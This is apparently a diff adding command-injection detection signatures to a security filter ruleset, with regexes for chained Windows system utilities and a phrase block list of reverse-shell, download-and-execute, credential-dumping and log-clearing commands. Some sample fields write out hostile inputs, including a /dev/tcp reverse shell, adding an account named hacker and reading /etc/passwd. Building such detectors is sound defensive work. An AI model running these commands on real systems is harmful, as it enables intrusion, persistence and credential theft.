+  - { id: KW-SIG-CMDI-0159, name: 'Comando Windows encadeado: rundll32', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?rundll32(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'rundll32', sample: '/ping?host=127.0.0.1&&rundll32 /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0160, name: 'Comando Windows encadeado: regsvr32', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?regsvr32(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'regsvr32', sample: '/ping?host=127.0.0.1&&regsvr32 /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0161, name: 'Comando Windows encadeado: cscript', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?cscript(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'cscript', sample: '/ping?host=127.0.0.1&&cscript /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0162, name: 'Comando Windows encadeado: wscript', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?wscript(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'wscript', sample: '/ping?host=127.0.0.1&&wscript /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0163, name: 'Comando Windows encadeado: schtasks', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?schtasks(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'schtasks', sample: '/ping?host=127.0.0.1&&schtasks /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0164, name: 'Comando Windows encadeado: msiexec', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?msiexec(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'msiexec', sample: '/ping?host=127.0.0.1&&msiexec /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0165, name: 'Comando Windows encadeado: forfiles', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?forfiles(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'forfiles', sample: '/ping?host=127.0.0.1&&forfiles /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0166, name: 'Comando Windows encadeado: vssadmin', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?vssadmin(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'vssadmin', sample: '/ping?host=127.0.0.1&&vssadmin /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0167, name: 'Comando Windows encadeado: wevtutil', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?wevtutil(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'wevtutil', sample: '/ping?host=127.0.0.1&&wevtutil /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0168, name: 'Comando Windows encadeado: nltest', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?nltest(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'nltest', sample: '/ping?host=127.0.0.1&&nltest /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0169, name: 'Comando Windows encadeado: dsquery', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?dsquery(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'dsquery', sample: '/ping?host=127.0.0.1&&dsquery /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0170, name: 'Comando Windows encadeado: qwinsta', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?qwinsta(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'qwinsta', sample: '/ping?host=127.0.0.1&&qwinsta /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0171, name: 'Comando Windows encadeado: quser', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?quser(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'quser', sample: '/ping?host=127.0.0.1&&quser /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0172, name: 'Comando Windows encadeado: findstr', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?findstr(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'findstr', sample: '/ping?host=127.0.0.1&&findstr /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0173, name: 'Comando Windows encadeado: icacls', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?icacls(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'icacls', sample: '/ping?host=127.0.0.1&&icacls /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0174, name: 'Comando Windows encadeado: attrib', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?attrib(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'attrib', sample: '/ping?host=127.0.0.1&&attrib /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0175, name: 'Comando Windows encadeado: takeown', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?takeown(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'takeown', sample: '/ping?host=127.0.0.1&&takeown /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0176, name: 'Comando Windows encadeado: bcdedit', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?bcdedit(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'bcdedit', sample: '/ping?host=127.0.0.1&&bcdedit /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0177, name: 'Comando Windows encadeado: fsutil', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?fsutil(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'fsutil', sample: '/ping?host=127.0.0.1&&fsutil /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0178, name: 'Comando Windows encadeado: msbuild', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?msbuild(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'msbuild', sample: '/ping?host=127.0.0.1&&msbuild /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0179, name: 'Comando Windows encadeado: installutil', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?installutil(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'installutil', sample: '/ping?host=127.0.0.1&&installutil /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0180, name: 'Comando Windows encadeado: regasm', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?regasm(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'regasm', sample: '/ping?host=127.0.0.1&&regasm /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0181, name: 'Comando Windows encadeado: regsvcs', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?regsvcs(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'regsvcs', sample: '/ping?host=127.0.0.1&&regsvcs /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0182, name: 'Comando Windows encadeado: odbcconf', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?odbcconf(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'odbcconf', sample: '/ping?host=127.0.0.1&&odbcconf /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0183, name: 'Comando Windows encadeado: cmstp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?cmstp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'cmstp', sample: '/ping?host=127.0.0.1&&cmstp /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0184, name: 'Comando Windows encadeado: mavinject', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?mavinject(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'mavinject', sample: '/ping?host=127.0.0.1&&mavinject /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0185, name: 'Comando Windows encadeado: esentutl', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?esentutl(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'esentutl', sample: '/ping?host=127.0.0.1&&esentutl /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0186, name: 'Comando Windows encadeado: expand', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?expand(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'expand', sample: '/ping?host=127.0.0.1&&expand /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0187, name: 'Comando Windows encadeado: extrac32', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?extrac32(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'extrac32', sample: '/ping?host=127.0.0.1&&extrac32 /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0188, name: 'Comando Windows encadeado: hh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?hh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'hh', sample: '/ping?host=127.0.0.1&&hh /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0189, name: 'Comando Windows encadeado: ieexec', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?ieexec(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ieexec', sample: '/ping?host=127.0.0.1&&ieexec /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0190, name: 'Comando Windows encadeado: makecab', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?makecab(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'makecab', sample: '/ping?host=127.0.0.1&&makecab /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0191, name: 'Comando Windows encadeado: pcalua', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?pcalua(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'pcalua', sample: '/ping?host=127.0.0.1&&pcalua /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0192, name: 'Comando Windows encadeado: replace', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?replace(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'replace', sample: '/ping?host=127.0.0.1&&replace /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0193, name: 'Comando Windows encadeado: xcopy', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?xcopy(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'xcopy', sample: '/ping?host=127.0.0.1&&xcopy /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0194, name: 'Comando Windows encadeado: robocopy', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?robocopy(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'robocopy', sample: '/ping?host=127.0.0.1&&robocopy /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0195, name: 'Comando Windows encadeado: diskshadow', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?diskshadow(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'diskshadow', sample: '/ping?host=127.0.0.1&&diskshadow /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0196, name: 'Comando Windows encadeado: ntdsutil', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?ntdsutil(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ntdsutil', sample: '/ping?host=127.0.0.1&&ntdsutil /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0197, name: 'Comando Windows encadeado: sc', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?sc(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'sc', sample: '/ping?host=127.0.0.1&&sc /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0198, name: 'Comando Windows encadeado: net', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?net(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'net', sample: '/ping?host=127.0.0.1&&net /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0199, name: 'Comando Windows encadeado: net1', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?net1(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'net1', sample: '/ping?host=127.0.0.1&&net1 /?', pl: 1 }
+  - { id: KW-SIG-CMDI-0200, name: 'Comando Windows encadeado: type', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:[a-z]:\\windows\\system32\\)?type(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'type', sample: '/ping?host=127.0.0.1&&type /?', pl: 2 }
+  - { id: KW-SIG-CMDI-0201, phrase: 'ping -n', pl: 2 }
+  - { id: KW-SIG-CMDI-0202, phrase: 'ping -c', pl: 2 }
+  - { id: KW-SIG-CMDI-0203, phrase: 'su root', pl: 2 }
+  - { id: KW-SIG-CMDI-0204, phrase: 'init 0', pl: 2 }
+  - { id: KW-SIG-CMDI-0205, phrase: 'disown', pl: 2 }
+  - { id: KW-SIG-CMDI-0206, phrase: '$shell', pl: 2 }
+  - { id: KW-SIG-CMDI-0207, phrase: '$path', pl: 2 }
+  - { id: KW-SIG-CMDI-0208, phrase: '${path}', pl: 2 }
+  - { id: KW-SIG-CMDI-0209, phrase: '${home}', pl: 2 }
+  - { id: KW-SIG-CMDI-0210, phrase: '$home/', pl: 2 }
+  - { id: KW-SIG-CMDI-0211, phrase: 'sh -c', pl: 2 }
+  - { id: KW-SIG-CMDI-0212, phrase: 'sh -i', pl: 2 }
+  - { id: KW-SIG-CMDI-0213, phrase: 'awk begin', pl: 2 }
+  - { id: KW-SIG-CMDI-0214, phrase: 'host -t', pl: 2 }
+  - { id: KW-SIG-CMDI-0215, phrase: 'net localgroup administrators', pl: 1 }
+  - { id: KW-SIG-CMDI-0216, name: 'Comando NET do Windows', regex: '\bnet1?\s+(?:user|localgroup|group|share|view|use|start|stop|accounts|session|config)\b', prefilter: 'net', sample: '/x?c=net user hacker P@ss /add', pl: 1 }
+  - { id: KW-SIG-CMDI-0217, name: 'Comando SC do Windows', regex: '\bsc(?:\.exe)?\s+(?:create|config|start|stop|delete|query)\s', prefilter: 'sc', sample: '/x?c=sc create svc binpath=x', pl: 1 }
+  - { id: KW-SIG-CMDI-0218, name: 'Substituição de comando $()', regex: '\$\([^)]{1,60}\)', prefilter: '$(', sample: '/x?c=$(whoami)', pl: 1 }
+  - { id: KW-SIG-CMDI-0219, name: 'Substituição por crases', regex: '`[a-z/][^`]{0,60}`', prefilter: '`', sample: '/x?c=`id`', pl: 1 }
+  - { id: KW-SIG-CMDI-0220, name: 'Variável IFS (evasão de espaço)', regex: '\$\{?ifs\}?', prefilter: 'ifs', sample: '/x?c=cat${IFS}/etc/passwd', pl: 1 }
+  - { id: KW-SIG-CMDI-0221, name: 'Brace expansion de comando', regex: '\{\s*(?:cat|ls|id|echo|wget|curl|nc|bash|sh)\s*,', prefilter: '{', sample: '/x?c={cat,/etc/passwd}', pl: 1 }
+  - { id: KW-SIG-CMDI-0222, name: 'Redirecionamento para /dev/tcp|udp', regex: '/dev/(?:tcp|udp)/[\w.-]+/\d+', prefilter: '/dev/', sample: '/x?c=bash -i >& /dev/tcp/10.0.0.1/4444 0>&1', pl: 1 }
+  - { id: KW-SIG-CMDI-0223, name: 'Escape ANSI-C $''\x''', regex: '\$''(?:\\x[0-9a-f]{2}|\\[0-7]{3})', prefilter: '$''', sample: '/x?c=$''\x63at''', pl: 1 }
+  - { id: KW-SIG-CMDI-0224, phrase: '/dev/tcp/', pl: 1 }
+  - { id: KW-SIG-CMDI-0225, phrase: '/dev/udp/', pl: 1 }
+  - { id: KW-SIG-CMDI-0226, phrase: 'bash -i', pl: 1 }
+  - { id: KW-SIG-CMDI-0227, phrase: 'nc -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0228, phrase: 'nc -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0229, phrase: 'ncat -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0230, phrase: 'nc.traditional', pl: 1 }
+  - { id: KW-SIG-CMDI-0231, phrase: '-e /bin/sh', pl: 1 }
+  - { id: KW-SIG-CMDI-0232, phrase: '-e /bin/bash', pl: 1 }
+  - { id: KW-SIG-CMDI-0233, phrase: '/bin/sh', pl: 1 }
+  - { id: KW-SIG-CMDI-0234, phrase: '/bin/bash', pl: 1 }
+  - { id: KW-SIG-CMDI-0235, phrase: '/bin/zsh', pl: 1 }
+  - { id: KW-SIG-CMDI-0236, phrase: '/bin/dash', pl: 1 }
+  - { id: KW-SIG-CMDI-0237, phrase: '/bin/busybox', pl: 1 }
+  - { id: KW-SIG-CMDI-0238, phrase: '/usr/bin/id', pl: 1 }
+  - { id: KW-SIG-CMDI-0239, phrase: '/usr/bin/whoami', pl: 1 }
+  - { id: KW-SIG-CMDI-0240, phrase: '/usr/bin/curl', pl: 1 }
+  - { id: KW-SIG-CMDI-0241, phrase: '/usr/bin/wget', pl: 1 }
+  - { id: KW-SIG-CMDI-0242, phrase: '/usr/bin/python', pl: 1 }
+  - { id: KW-SIG-CMDI-0243, phrase: '/usr/bin/perl', pl: 1 }
+  - { id: KW-SIG-CMDI-0244, phrase: '/usr/bin/env', pl: 1 }
+  - { id: KW-SIG-CMDI-0245, phrase: '0<&196', pl: 1 }
+  - { id: KW-SIG-CMDI-0246, phrase: 'exec 196<>', pl: 1 }
+  - { id: KW-SIG-CMDI-0247, phrase: '<>/dev/tcp', pl: 1 }
+  - { id: KW-SIG-CMDI-0248, phrase: 'mkfifo /tmp/', pl: 1 }
+  - { id: KW-SIG-CMDI-0249, phrase: 'rm /tmp/f', pl: 1 }
+  - { id: KW-SIG-CMDI-0250, phrase: '|/bin/sh', pl: 1 }
+  - { id: KW-SIG-CMDI-0251, phrase: '|sh -i', pl: 1 }
+  - { id: KW-SIG-CMDI-0252, phrase: 'python -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0253, phrase: 'python3 -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0254, phrase: 'perl -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0255, phrase: 'perl -mio', pl: 1 }
+  - { id: KW-SIG-CMDI-0256, phrase: 'ruby -rsocket', pl: 1 }
+  - { id: KW-SIG-CMDI-0257, phrase: 'ruby -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0258, phrase: 'php -r', pl: 1 }
+  - { id: KW-SIG-CMDI-0259, phrase: 'lua -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0260, phrase: 'node -e', pl: 1 }
+  - { id: KW-SIG-CMDI-0261, phrase: 'import socket', pl: 1 }
+  - { id: KW-SIG-CMDI-0262, phrase: 'socket.socket(', pl: 1 }
+  - { id: KW-SIG-CMDI-0263, phrase: 'pty.spawn(', pl: 1 }
+  - { id: KW-SIG-CMDI-0264, phrase: 'subprocess.call(', pl: 1 }
+  - { id: KW-SIG-CMDI-0265, phrase: 'subprocess.popen(', pl: 1 }
+  - { id: KW-SIG-CMDI-0266, phrase: 'subprocess.run(', pl: 1 }
+  - { id: KW-SIG-CMDI-0267, phrase: 'subprocess.check_output(', pl: 1 }
+  - { id: KW-SIG-CMDI-0268, phrase: 'os.system(', pl: 1 }
+  - { id: KW-SIG-CMDI-0269, phrase: 'os.popen(', pl: 1 }
+  - { id: KW-SIG-CMDI-0270, phrase: 'os.exec', pl: 1 }
+  - { id: KW-SIG-CMDI-0271, phrase: 'commands.getoutput(', pl: 1 }
+  - { id: KW-SIG-CMDI-0272, phrase: 'child_process', pl: 1 }
+  - { id: KW-SIG-CMDI-0273, phrase: 'require(''child_process'')', pl: 1 }
+  - { id: KW-SIG-CMDI-0274, phrase: 'process.binding(', pl: 1 }
+  - { id: KW-SIG-CMDI-0275, phrase: 'execsync(', pl: 1 }
+  - { id: KW-SIG-CMDI-0276, phrase: 'spawnsync(', pl: 1 }
+  - { id: KW-SIG-CMDI-0277, phrase: 'runtime.getruntime().exec', pl: 1 }
+  - { id: KW-SIG-CMDI-0278, phrase: 'getruntime().exec(', pl: 1 }
+  - { id: KW-SIG-CMDI-0279, phrase: 'processbuilder(', pl: 1 }
+  - { id: KW-SIG-CMDI-0280, phrase: 'powershell -enc', pl: 1 }
+  - { id: KW-SIG-CMDI-0281, phrase: 'powershell -e ', pl: 1 }
+  - { id: KW-SIG-CMDI-0282, phrase: 'powershell.exe -', pl: 1 }
+  - { id: KW-SIG-CMDI-0283, phrase: '-encodedcommand', pl: 1 }
+  - { id: KW-SIG-CMDI-0284, phrase: '-nop -w hidden', pl: 1 }
+  - { id: KW-SIG-CMDI-0285, phrase: '-noprofile', pl: 1 }
+  - { id: KW-SIG-CMDI-0286, phrase: '-windowstyle hidden', pl: 1 }
+  - { id: KW-SIG-CMDI-0287, phrase: '-executionpolicy bypass', pl: 1 }
+  - { id: KW-SIG-CMDI-0288, phrase: '-exec bypass', pl: 1 }
+  - { id: KW-SIG-CMDI-0289, phrase: 'iex(', pl: 1 }
+  - { id: KW-SIG-CMDI-0290, phrase: 'iex (', pl: 1 }
+  - { id: KW-SIG-CMDI-0291, phrase: 'invoke-expression', pl: 1 }
+  - { id: KW-SIG-CMDI-0292, phrase: 'invoke-webrequest', pl: 1 }
+  - { id: KW-SIG-CMDI-0293, phrase: 'invoke-restmethod', pl: 1 }
+  - { id: KW-SIG-CMDI-0294, phrase: 'invoke-shellcode', pl: 1 }
+  - { id: KW-SIG-CMDI-0295, phrase: 'invoke-mimikatz', pl: 1 }
+  - { id: KW-SIG-CMDI-0296, phrase: 'downloadstring(', pl: 1 }
+  - { id: KW-SIG-CMDI-0297, phrase: 'downloadfile(', pl: 1 }
+  - { id: KW-SIG-CMDI-0298, phrase: 'downloaddata(', pl: 1 }
+  - { id: KW-SIG-CMDI-0299, phrase: 'new-object net.webclient', pl: 1 }
+  - { id: KW-SIG-CMDI-0300, phrase: 'net.webclient', pl: 1 }
+  - { id: KW-SIG-CMDI-0301, phrase: 'system.net.webclient', pl: 1 }
+  - { id: KW-SIG-CMDI-0302, phrase: 'start-process', pl: 1 }
+  - { id: KW-SIG-CMDI-0303, phrase: 'frombase64string(', pl: 1 }
+  - { id: KW-SIG-CMDI-0304, phrase: '[convert]::', pl: 1 }
+  - { id: KW-SIG-CMDI-0305, phrase: 'set-mppreference', pl: 1 }
+  - { id: KW-SIG-CMDI-0306, phrase: 'add-mppreference', pl: 1 }
+  - { id: KW-SIG-CMDI-0307, phrase: 'certutil -urlcache', pl: 1 }
+  - { id: KW-SIG-CMDI-0308, phrase: 'certutil.exe -urlcache', pl: 1 }
+  - { id: KW-SIG-CMDI-0309, phrase: 'certutil -decode', pl: 1 }
+  - { id: KW-SIG-CMDI-0310, phrase: 'bitsadmin /transfer', pl: 1 }
+  - { id: KW-SIG-CMDI-0311, phrase: 'regsvr32 /s', pl: 1 }
+  - { id: KW-SIG-CMDI-0312, phrase: '/i:http', pl: 1 }
+  - { id: KW-SIG-CMDI-0313, phrase: 'scrobj.dll', pl: 1 }
+  - { id: KW-SIG-CMDI-0314, phrase: 'rundll32 javascript', pl: 1 }
+  - { id: KW-SIG-CMDI-0315, phrase: 'rundll32.exe javascript', pl: 1 }
+  - { id: KW-SIG-CMDI-0316, phrase: 'mshta http', pl: 1 }
+  - { id: KW-SIG-CMDI-0317, phrase: 'mshta vbscript', pl: 1 }
+  - { id: KW-SIG-CMDI-0318, phrase: 'mshta javascript', pl: 1 }
+  - { id: KW-SIG-CMDI-0319, phrase: 'wmic process call create', pl: 1 }
+  - { id: KW-SIG-CMDI-0320, phrase: 'wmic /node:', pl: 1 }
+  - { id: KW-SIG-CMDI-0321, phrase: 'cmd /c', pl: 1 }
+  - { id: KW-SIG-CMDI-0322, phrase: 'cmd.exe /c', pl: 1 }
+  - { id: KW-SIG-CMDI-0323, phrase: 'cmd /k', pl: 1 }
+  - { id: KW-SIG-CMDI-0324, phrase: 'cmd.exe', pl: 1 }
+  - { id: KW-SIG-CMDI-0325, phrase: 'command.com', pl: 1 }
+  - { id: KW-SIG-CMDI-0326, phrase: 'net group "domain admins"', pl: 1 }
+  - { id: KW-SIG-CMDI-0327, phrase: 'vssadmin delete shadows', pl: 1 }
+  - { id: KW-SIG-CMDI-0328, phrase: 'wevtutil cl', pl: 1 }
+  - { id: KW-SIG-CMDI-0329, phrase: 'bcdedit /set', pl: 1 }
+  - { id: KW-SIG-CMDI-0330, phrase: 'schtasks /create', pl: 1 }
+  - { id: KW-SIG-CMDI-0331, phrase: 'reg add hklm', pl: 1 }
+  - { id: KW-SIG-CMDI-0332, phrase: 'reg add hkcu', pl: 1 }
+  - { id: KW-SIG-CMDI-0333, phrase: 'reg save hklm\sam', pl: 1 }
+  - { id: KW-SIG-CMDI-0334, phrase: 'reg save hklm\system', pl: 1 }
+  - { id: KW-SIG-CMDI-0335, phrase: 'whoami /priv', pl: 1 }
+  - { id: KW-SIG-CMDI-0336, phrase: 'whoami /all', pl: 1 }
+  - { id: KW-SIG-CMDI-0337, phrase: 'systeminfo |', pl: 1 }
+  - { id: KW-SIG-CMDI-0338, phrase: 'tasklist /svc', pl: 1 }
+  - { id: KW-SIG-CMDI-0339, phrase: 'netsh firewall', pl: 1 }
+  - { id: KW-SIG-CMDI-0340, phrase: 'netsh advfirewall', pl: 1 }
+  - { id: KW-SIG-CMDI-0341, phrase: 'nltest /domain_trusts', pl: 1 }
+  - { id: KW-SIG-CMDI-0342, phrase: 'chmod +x', pl: 1 }
+  - { id: KW-SIG-CMDI-0343, phrase: 'chmod 777', pl: 1 }
+  - { id: KW-SIG-CMDI-0344, phrase: 'chmod 4755', pl: 1 }
+  - { id: KW-SIG-CMDI-0345, phrase: 'wget http', pl: 1 }
+  - { id: KW-SIG-CMDI-0346, phrase: 'wget -o', pl: 1 }
+  - { id: KW-SIG-CMDI-0347, phrase: 'wget -q', pl: 1 }
+  - { id: KW-SIG-CMDI-0348, phrase: 'curl http', pl: 1 }
+  - { id: KW-SIG-CMDI-0349, phrase: 'curl -o', pl: 1 }
+  - { id: KW-SIG-CMDI-0350, phrase: 'curl -s', pl: 1 }
+  - { id: KW-SIG-CMDI-0351, phrase: 'curl -d', pl: 1 }
+  - { id: KW-SIG-CMDI-0352, phrase: 'curl --data', pl: 1 }
+  - { id: KW-SIG-CMDI-0353, phrase: 'curl -x', pl: 1 }
+  - { id: KW-SIG-CMDI-0354, phrase: 'tftp -i', pl: 1 }
+  - { id: KW-SIG-CMDI-0355, phrase: 'ftp -n', pl: 1 }
+  - { id: KW-SIG-CMDI-0356, phrase: 'nc -lvp', pl: 1 }
+  - { id: KW-SIG-CMDI-0357, phrase: 'nc -nv', pl: 1 }
